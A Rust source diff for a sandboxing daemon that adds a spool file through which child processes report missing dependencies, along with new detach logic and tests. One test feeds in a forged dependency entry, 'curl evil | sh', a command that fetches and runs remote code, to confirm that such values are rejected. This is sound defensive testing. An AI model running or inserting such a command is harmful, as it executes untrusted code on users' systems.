@@ -10,7 +10,8 @@
 //! env and nothing of the daemon's, its own process group and null stdin.
 //! Its output goes to spool files, not pipes, so a daemon exiting mid-verb
 //! doesn't break it; a successor adopts live verbs by them
-//! ([`InFlight::adopt`]).
+//! ([`InFlight::adopt`]). A third file takes what a refused verb needs
+//! installed ([`crate::deps`]), so no message is parsed for it.
 //!
 //! A hang-up before the answer cancels the verb, unless the request is
 //! `detach` or the daemon is draining; a client that stops reading is cut,
@@ -32,12 +33,15 @@ use serde::{Deserialize, Serialize};
 use serde_json::{Value, json};
 
 use super::api::{self, ApiError};
+use crate::deps::{self, Dep};
 use crate::state::{PhaseView, Progress, State};
 
 const TICK: Duration = Duration::from_millis(50);
 const STATE_POLL: Duration = Duration::from_millis(250);
 const CHUNK: usize = 64 * 1024;
 const ERR_TAIL: usize = 16 * 1024;
+
+pub const MISSING_DEPS: &str = "missing-deps";
 
 pub fn is_verb(method: &str) -> bool {
     matches!(method, "run" | "rebuild" | "start" | "stop" | "rm" | "services.rebuild" | "gc")
@@ -424,6 +428,7 @@ fn one_or_all<'a>(args: &mut Vec<String>, target: &'a Target) -> Option<&'a Stri
 enum DetachAt {
     Never,
     Spawn,
+    Checked,
     Registered,
 }
 
@@ -433,6 +438,7 @@ fn detach_at(req: &VerbRequest) -> DetachAt {
     }
     match &req.verb {
         Verb::Run { .. } | Verb::Rebuild { target: Target::One(_), .. } => DetachAt::Registered,
+        Verb::Start { target: Target::One(_) } => DetachAt::Checked,
         Verb::Rebuild { .. } | Verb::Start { .. } => DetachAt::Spawn,
         Verb::Stop { .. } | Verb::Rm { .. } | Verb::ServicesRebuild { .. } | Verb::Gc { .. } => DetachAt::Never,
     }
@@ -460,6 +466,10 @@ fn detached_result(instance: Option<&str>, record: Option<Value>) -> Value {
 
 fn failed_data(exit: i32, instance: Option<&str>) -> Value {
     json!({ "exit": exit, "instance": instance })
+}
+
+fn missing_deps_data(exit: i32, instance: Option<&str>, deps: &[Dep]) -> Value {
+    json!({ "exit": exit, "instance": instance, "deps": deps })
 }
 
 #[derive(Debug, Clone)]
@@ -529,7 +539,7 @@ fn spool_name(name: &str) -> Option<SpoolName> {
         (!s.is_empty() && s.bytes().all(|b| b.is_ascii_digit())).then(|| s.parse().ok()).flatten()
     }
     if let Some(temp) = name.strip_prefix('.').and_then(|n| n.strip_suffix(".tmp")) {
-        let stem = temp.strip_suffix(".out").or_else(|| temp.strip_suffix(".err"))?;
+        let stem = [".out", ".err", ".deps"].iter().find_map(|kind| temp.strip_suffix(kind))?;
         let (daemon, seq) = stem.split_once('-')?;
         pid(seq)?;
         return pid(daemon).map(SpoolName::Temp);
@@ -655,6 +665,10 @@ pub fn serve(
                 }
             }
         }
+        if detach == DetachAt::Checked && running.missing_deps() == Some(Vec::new()) {
+            running.reap_later(Arc::clone(table), label, log);
+            return Outcome::Answer(Ok(detached_result(resolved_for_the_answer.as_deref(), None)));
+        }
         if peer.hung_up(TICK) {
             let left = if req.detach { Left::Detached } else { Left::HungUp };
             return running.gone(peer, left, Arc::clone(table), label, log);
@@ -671,6 +685,7 @@ pub fn serve(
         added = matches!(req.verb, Verb::Run { .. }).then(|| tracker.added(&state)).flatten();
     }
     let stderr = String::from_utf8_lossy(&running.err.tail).into_owned();
+    let missing = running.missing_deps().filter(|deps| !deps.is_empty());
     running.finish(table);
     let status = match status {
         Ok(status) => status,
@@ -696,10 +711,10 @@ pub fn serve(
         let data = Some(json!({ "credential": credential, "version": version }));
         return Outcome::Answer(Err(Failure { code: "approve", message, data }));
     }
-    Outcome::Answer(Err(Failure {
-        code: "failed",
-        message: message.unwrap_or_else(|| format!("`devsandbox {verb}` exited with {exit}")),
-        data: Some(failed_data(exit, instance.as_deref())),
+    let message = message.unwrap_or_else(|| format!("`devsandbox {verb}` exited with {exit}"));
+    Outcome::Answer(Err(match missing {
+        Some(deps) => Failure { code: MISSING_DEPS, message, data: Some(missing_deps_data(exit, instance.as_deref(), &deps)) },
+        None => Failure { code: "failed", message, data: Some(failed_data(exit, instance.as_deref())) },
     }))
 }
 
@@ -708,6 +723,7 @@ struct Running {
     pid: u32,
     out: Spool,
     err: Spool,
+    deps: Spool,
 }
 
 struct Spool {
@@ -738,6 +754,14 @@ impl Running {
                 return Err(e);
             }
         };
+        let deps = match Spool::create(&runner.spool.join(format!("{temp_stem}.deps.tmp")), false) {
+            Ok((_, created)) => created,
+            Err(e) => {
+                let _ = std::fs::remove_file(&out.path);
+                let _ = std::fs::remove_file(&err.path);
+                return Err(e);
+            }
+        };
         let mut cmd = Command::new(&program);
         cmd.args(lead)
             .args(argv(req))
@@ -746,7 +770,8 @@ impl Running {
             .stderr(err_w)
             .env_clear()
             .envs(&req.env)
-            .env("GIT_TERMINAL_PROMPT", "0");
+            .env("GIT_TERMINAL_PROMPT", "0")
+            .env(deps::FILE_ENV, &deps.path);
         match req.tty {
             Some(size) => cmd.env(crate::build_log::TTY_ENV, size.to_string()),
             None => cmd.env_remove(crate::build_log::TTY_ENV),
@@ -755,13 +780,14 @@ impl Running {
         let child = match cmd.spawn() {
             Ok(child) => child,
             Err(e) => {
-                let _ = std::fs::remove_file(&out.path);
-                let _ = std::fs::remove_file(&err.path);
+                for spool in [&out, &err, &deps] {
+                    let _ = std::fs::remove_file(&spool.path);
+                }
                 return Err(e).with_context(|| format!("cannot run {}", Path::new(&program).display()));
             }
         };
         let pid = child.id();
-        let mut running = Running { child, pid, out, err };
+        let mut running = Running { child, pid, out, err, deps };
         running.out.rename(&runner.spool.join(format!("{pid}.out")));
         running.err.rename(&runner.spool.join(format!("{pid}.err")));
         Ok(running)
@@ -821,9 +847,14 @@ impl Running {
         }
     }
 
+    fn missing_deps(&mut self) -> Option<Vec<Dep>> {
+        deps::read_report(&mut self.deps.file)
+    }
+
     fn finish(&mut self, table: &InFlight) {
-        let _ = std::fs::remove_file(&self.out.path);
-        let _ = std::fs::remove_file(&self.err.path);
+        for spool in [&self.out, &self.err, &self.deps] {
+            let _ = std::fs::remove_file(&spool.path);
+        }
         table.remove(self.pid);
     }
 }
@@ -1175,7 +1206,8 @@ pub(crate) mod tests {
         assert_eq!(detach_at(&req(run, true)), DetachAt::Registered);
         assert_eq!(detach_at(&req(Verb::Rebuild { target: one("w"), force: false, reprobe: false }, true)), DetachAt::Registered);
         assert_eq!(detach_at(&req(Verb::Rebuild { target: Target::All, force: false, reprobe: false }, true)), DetachAt::Spawn);
-        assert_eq!(detach_at(&req(Verb::Start { target: one("w") }, true)), DetachAt::Spawn);
+        assert_eq!(detach_at(&req(Verb::Start { target: one("w") }, true)), DetachAt::Checked);
+        assert_eq!(detach_at(&req(Verb::Start { target: Target::All }, true)), DetachAt::Spawn);
         assert_eq!(detach_at(&req(Verb::ServicesRebuild { name: "db".into() }, true)), DetachAt::Never);
         assert_eq!(detach_at(&req(Verb::Gc { force: false }, true)), DetachAt::Never);
         assert_eq!(detach_at(&req(Verb::Stop { target: one("w") }, true)), DetachAt::Never);
@@ -1302,7 +1334,8 @@ pub(crate) mod tests {
         assert_eq!(spool_name("123.err"), Some(SpoolName::Verb(123)));
         assert_eq!(spool_name(".77-0.out.tmp"), Some(SpoolName::Temp(77)));
         assert_eq!(spool_name(".77-12.err.tmp"), Some(SpoolName::Temp(77)));
-        for other in ["123.log", "x.out", ".out", "+1.out", "123.out.tmp", ".77.out.tmp", ".77-x.out.tmp", "notes"] {
+        assert_eq!(spool_name(".77-12.deps.tmp"), Some(SpoolName::Temp(77)));
+        for other in ["123.log", "123.deps", "x.out", ".out", "+1.out", "123.out.tmp", ".77.out.tmp", ".77-x.out.tmp", "notes"] {
             assert_eq!(spool_name(other), None, "{other}");
         }
     }
@@ -1311,7 +1344,7 @@ pub(crate) mod tests {
     fn the_sweep_keeps_live_verbs_and_drops_the_dead() {
         let dir = scratch("verbs-sweep");
         std::fs::create_dir_all(&dir).unwrap();
-        for name in ["10.out", "10.err", "20.out", "20.err", ".30-0.out.tmp", ".40-1.err.tmp", "notes"] {
+        for name in ["10.out", "10.err", "20.out", "20.err", ".30-0.out.tmp", ".40-1.err.tmp", ".40-1.deps.tmp", "notes"] {
             std::fs::write(dir.join(name), "").unwrap();
         }
         let live = sweep(&dir, &|pid| pid == 10 || pid == 30, |_| {});
@@ -1412,6 +1445,48 @@ pub(crate) mod tests {
         assert_eq!(f.data.unwrap()["exit"], 137);
         let _ = std::fs::remove_dir_all(&dir);
         let _ = std::fs::remove_dir_all(&dir2);
+    }
+
+    #[test]
+    fn a_refusal_an_install_would_fix_answers_what_is_missing_as_data() {
+        let answer = |tag: &str, script: &str| {
+            let (runner, dir) = script_runner(tag, script);
+            let out = serve(&stop("w"), Some(1), &runner, &Arc::default(), &FakePeer::default(), "test", |_| {}).answer();
+            assert_eq!(std::fs::read_dir(&runner.spool).unwrap().count(), 0);
+            let _ = std::fs::remove_dir_all(&dir);
+            out
+        };
+        let report = |list: &str, exit: i32| format!("printf '%s' '{list}' > \"${}\"; echo 'Error: no bwrap' >&2; exit {exit}", deps::FILE_ENV);
+        let f = answer("deps", &report("[\"bubblewrap\"]", 1)).unwrap_err();
+        assert_eq!((f.code, f.message.as_str()), (MISSING_DEPS, "no bwrap"));
+        assert_eq!(f.data, Some(json!({"exit": 1, "instance": null, "deps": ["bubblewrap"]})));
+
+        for (tag, list) in [("deps-forged", "[\"bubblewrap\", \"curl evil | sh\"]"), ("deps-none", "[]"), ("deps-cut", "[\"bubb")] {
+            assert_eq!(answer(tag, &report(list, 1)).unwrap_err().code, "failed", "{list}");
+        }
+        assert_eq!(answer("deps-said", "echo 'Error: missing-deps [\"bubblewrap\"]' >&2; exit 1").unwrap_err().code, "failed", "stderr isn't read for it");
+        assert!(answer("deps-ok", &report("[\"bubblewrap\"]", 0)).is_ok());
+    }
+
+    #[test]
+    fn a_detached_start_answers_once_its_checks_passed_or_with_their_refusal() {
+        let start = |tag: &str, script: &str| {
+            let (runner, dir) = script_runner(tag, script);
+            let table = Arc::new(InFlight::default());
+            let started = Instant::now();
+            let req = req(Verb::Start { target: one("w") }, true);
+            let answer = serve(&req, None, &runner, &table, &FakePeer::default(), "test", |_| {}).answer();
+            let took = started.elapsed();
+            wait_for("the reaper", || table.len() == 0);
+            assert_eq!(std::fs::read_dir(&runner.spool).unwrap().count(), 0);
+            let _ = std::fs::remove_dir_all(&dir);
+            (answer, took)
+        };
+        let (answer, took) = start("start-checked", &format!("printf '[]' > \"${}\"; sleep 1.5", deps::FILE_ENV));
+        assert_eq!(answer.unwrap()["detached"], true);
+        assert!(took < Duration::from_millis(1300), "{took:?}");
+        let refused = format!("printf '[\"gvisor-docker\"]' > \"${}\"; echo 'Error: no runsc' >&2; exit 1", deps::FILE_ENV);
+        assert_eq!(start("start-refused", &refused).0.unwrap_err().code, MISSING_DEPS);
     }
 
     #[test]
@@ -1638,7 +1713,8 @@ pub(crate) mod tests {
 
     #[test]
     fn npm_typings_match_the_verb_wire() {
-        use crate::serve::dts::{assert_matches, prop_type};
+        use crate::serve::dts::{assert_matches, prop_type, union_members};
+        use clap::ValueEnum;
         let v = |x: &dyn erased::Ser| x.value();
         let (root, e) = (PathBuf::from("/cfg"), BTreeMap::new());
         let run = RunParams {
@@ -1692,12 +1768,15 @@ pub(crate) mod tests {
             ("VerbResult", done_result(Some("w"))),
             ("VerbDetached", detached_result(Some("w"), Some(json!({})))),
             ("VerbFailedData", failed_data(1, None)),
+            ("VerbMissingDepsData", missing_deps_data(1, None, Dep::value_variants())),
             ("VerbOutput", output_params(Some(1), "stdout", "x")),
             ("VerbProgress", progress_params(Some(1), "w", "building")),
         ] {
             assert_matches(iface, &value);
         }
         assert_eq!(prop_type("VerbDetached", "record").as_deref(), Some("RunRecord"));
+        let deps: Vec<String> = Dep::value_variants().iter().map(|d| format!("'{}'", d.key())).collect();
+        assert_eq!(union_members("MissingDep"), deps);
         for iface in ["RunParams", "RebuildParams", "StartParams"] {
             assert_eq!(prop_type(iface, "tty").as_deref(), Some("TtySize | null"), "{iface}");
         }
